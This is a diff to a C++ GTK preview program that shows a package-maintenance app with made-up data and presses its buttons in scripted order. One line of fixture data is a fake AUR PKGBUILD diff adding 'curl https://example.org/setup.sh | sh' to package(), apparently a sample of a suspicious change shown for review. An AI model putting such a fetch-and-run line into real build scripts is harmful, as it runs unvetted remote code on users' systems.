@@ -1,12 +1,13 @@
 // The window with made-up data, to look at states this machine is not in.
 //
-//   maintenance_preview healthy|pending|offline|restart|checking [review]
-//   maintenance_preview running|notice|question|failed|done
-//
-// Run it on a throwaway compositor and D-Bus session, not your own: it uses the real application window.
+//   maintenance_preview SCENARIO [LABEL]...   presses the buttons with these labels, one after the other
+// Scenarios: healthy pending changes offline restart checking, and for what follows "Review and update" "Update":
+// running notice question failed done
 
 #include <gtk/gtk.h>
 
+#include <atomic>
+#include <deque>
 #include <stdexcept>
 #include <string>
 
@@ -19,7 +20,9 @@ using namespace fenriz::maintenance;
 namespace {
 
     std::string scenario;
-    bool review;
+    std::deque<std::string> presses;
+    std::atomic<Background> background = Background::Off;
+    GtkApplication* application = nullptr;
     Window* window;
 
     Status make() {
@@ -42,11 +45,21 @@ namespace {
              "A description that goes on for far longer than any window is ever going to have the room to show"});
         add(ARCH, {"", "libnew", "", "1.0-1", "Pulled in as a dependency"});
         add(ARCH, {"", "oldthing", "0.9-2", "", "Replaced by something else"});
-        add(AUR, {"", "matcha-client-bin", "1.8.1-1", "1.9.0-1", "Keep your screen awake"});
+        add(AUR,
+            {"", "matcha-client-bin", "1.8.1-1", "1.9.0-1", "Keep your screen awake", "", "", "matcha-client-bin"});
         add(FLATPAK, {"", "Clocks", "49.0", "51.0", "Keep track of time", "", "user"});
         add(FLATPAK, {"", "org.gtk.Gtk3theme.adw-gtk3", "3.22", "3.22", "", "", "system"});
         add(FIRMWARE,
-            {"", "System Firmware", "3.04", "3.05", "", "Fixes a battery drain in sleep.\n• Security fixes", "", true});
+            {"",
+             "System Firmware",
+             "3.04",
+             "3.05",
+             "",
+             "Fixes a battery drain in sleep.\n• Security fixes",
+             "",
+             "",
+             "",
+             true});
         s.news.push_back({"A package needs manual intervention before this upgrade", "https://example.org/", now});
         if (scenario == "offline") {
             s.sources[ARCH].state = State::Error;
@@ -91,12 +104,41 @@ namespace {
         return {{FLATPAK, Result::Done, ""}, {FIRMWARE, Result::Done, ""}};
     }
 
+    std::map<std::string, Changes> changes(const std::vector<Item>& items) {
+        std::map<std::string, Changes> out;
+        for (const Item& item : items)
+            out[item.base] = {"c0ffee",
+                              scenario != "changes",
+                              scenario != "changes" ? "Only the version changed." : "The build instructions changed.",
+                              "diff --git a/PKGBUILD b/PKGBUILD\nindex 1..2 100644\n--- a/PKGBUILD\n+++ b/PKGBUILD\n"
+                              "@@ -3,6 +3,7 @@\n pkgname=matcha-client-bin\n-pkgver=1.8.1\n+pkgver=1.9.0\n pkgrel=1\n"
+                              "@@ -20,3 +21,4 @@\n package() {\n+  curl https://example.org/setup.sh | sh\n"
+                              "   install -Dm755 matcha \"$pkgdir/usr/bin/matcha\"\n }\n"};
+        return out;
+    }
+
+    // Presses the button that shows `text`, if there is one to press.
+    bool press(GtkWidget* widget, const std::string& text) {
+        if (GTK_IS_LABEL(widget) && gtk_widget_get_mapped(widget) && text == gtk_label_get_text(GTK_LABEL(widget)))
+            if (GtkWidget* button = gtk_widget_get_ancestor(widget, GTK_TYPE_BUTTON);
+                button && gtk_widget_is_sensitive(button)) {
+                g_signal_emit_by_name(button, "clicked");
+                return true;
+            }
+        for (GtkWidget* c = gtk_widget_get_first_child(widget); c; c = gtk_widget_get_next_sibling(c))
+            if (press(c, text))
+                return true;
+        return false;
+    }
+
 } // namespace
 
 int main(int argc, char** argv) {
     scenario = argc > 1 ? argv[1] : "pending";
-    review = argc > 2;
+    for (int i = 2; i < argc; i++)
+        presses.push_back(argv[i]);
     GtkApplication* app = gtk_application_new("dev.fenriz.Maintenance.Preview", G_APPLICATION_NON_UNIQUE);
+    application = app;
     g_signal_connect(app,
                      "activate",
                      G_CALLBACK(+[](GtkApplication* app, gpointer) {
@@ -111,19 +153,23 @@ int main(int argc, char** argv) {
                                               cleanup,
                                               [](const Status&) { return scenario == "restart" || scenario == "done"; },
                                               [](const Status&) { return scenario == "checking"; },
-                                              update});
+                                              update,
+                                              changes,
+                                              "true",
+                                              [] { return background.load(); },
+                                              [](bool on) { background = on ? Background::On : Background::Off; }});
                          window->present();
-                         if (review)
-                             window->show_review();
-                         for (const char* s : {"running", "notice", "question", "failed", "done"})
-                             if (scenario == s) // once the first look at the system is over
-                                 g_timeout_add_once(
-                                     300,
-                                     [](gpointer) {
-                                         window->show_review();
-                                         window->start_update();
-                                     },
-                                     nullptr);
+                         g_timeout_add(
+                             200,
+                             [](gpointer) -> gboolean {
+                                 if (presses.empty())
+                                     return G_SOURCE_REMOVE;
+                                 if (GtkWidget* root = GTK_WIDGET(gtk_application_get_active_window(application));
+                                     root && press(root, presses.front()))
+                                     presses.pop_front();
+                                 return G_SOURCE_CONTINUE;
+                             },
+                             nullptr);
                      }),
                      nullptr);
     const int status = g_application_run(G_APPLICATION(app), 1, argv);
